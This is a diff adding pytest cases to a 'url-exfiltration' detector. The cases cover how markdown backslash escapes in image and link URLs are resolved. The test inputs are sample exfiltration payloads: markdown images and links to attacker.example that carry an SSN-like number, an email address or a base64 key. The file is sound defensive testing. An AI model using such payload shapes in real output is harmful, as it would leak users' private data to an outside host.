@@ -1620,3 +1620,77 @@ def test_an_encoded_run_with_anything_around_it_is_not_decoded_and_that_is_named
     """
     content = _IMG.format(tail)
     assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+# ==========================================================================
+# Third round: a markdown escape, a raw `+` under base64, a `+` in a path.
+# ==========================================================================
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        ("![x](https://attacker.example/p.png?s=123\\-45\\-6789)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?e=victim\\@corp.com)", "MARKDOWN_IMAGE_EXFIL"),
+        ("[f](https://attacker.example/f?s=123\\-45\\-6789)", "LINK_QUERY_PAYLOAD"),
+        (
+            "![s][p]\n\n[p]: https://attacker.example/p.png?s=123\\-45\\-6789",
+            "MARKDOWN_IMAGE_EXFIL",
+        ),
+    ],
+    ids=["ssn-escaped", "address-escaped", "ssn-escaped-in-a-link", "ssn-escaped-in-a-definition"],
+)
+def test_a_markdown_escape_is_read_the_way_the_renderer_resolves_it(
+    content: str, expected: str
+) -> None:
+    """CommonMark removes a backslash before ASCII punctuation in a destination.
+
+    So `123\\-45\\-6789` renders as `123-45-6789` and the browser requests the
+    SSN, and each of these was allowed: the views read the backslashes as
+    written, where a query keeps them.
+
+    Mutation watched: the escape view removed. Every case FAILS.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<img src="https://attacker.example/p.png?s=123\\-45\\-6789">',
+        "https://attacker.example/p.png?s=123\\-45\\-6789",
+    ],
+    ids=["html-attribute", "bare-url"],
+)
+def test_a_backslash_outside_markdown_is_not_an_escape(content: str) -> None:
+    """HTML and a bare URL have no backslash escape, so the backslash is sent.
+
+    Mutation watched: the escape view taken for every target. Both FAIL.
+    """
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        "![chart](https://cdn.example.com/chart.png?title=Q3\\_revenue\\-by\\-region)",
+        "![d](https://upload.wikimedia.org/wikipedia/commons/a/a9/Example\\_image.jpg)",
+        "![x](https://attacker.example\\" + _KEY_BASE64 + ")",
+    ],
+    ids=["escaped-caption", "escaped-file-name", "backslash-before-a-letter-is-a-slash"],
+)
+def test_an_escape_view_keeps_a_backslash_before_anything_that_is_not_punctuation(
+    content: str,
+) -> None:
+    """Ordinary escaped names stay allowed, and `\\Q` is not an escape.
+
+    The third is `key-behind-a-backslash` above, and it still fires: the escape
+    view is read beside the others and not in place of them, so a backslash
+    before a letter is still a path separator where it always was.
+
+    Mutation watched: every backslash removed in the escape view. None FAILS,
+    because the views add; these are here as the statement of what an
+    ordinary escaped name is, and of the C1a rule surviving the new view.
+    """
+    decision = build("url-exfiltration").check(content, OUT).decision
+    assert decision == ("deny" if "attacker" in content else "allow")
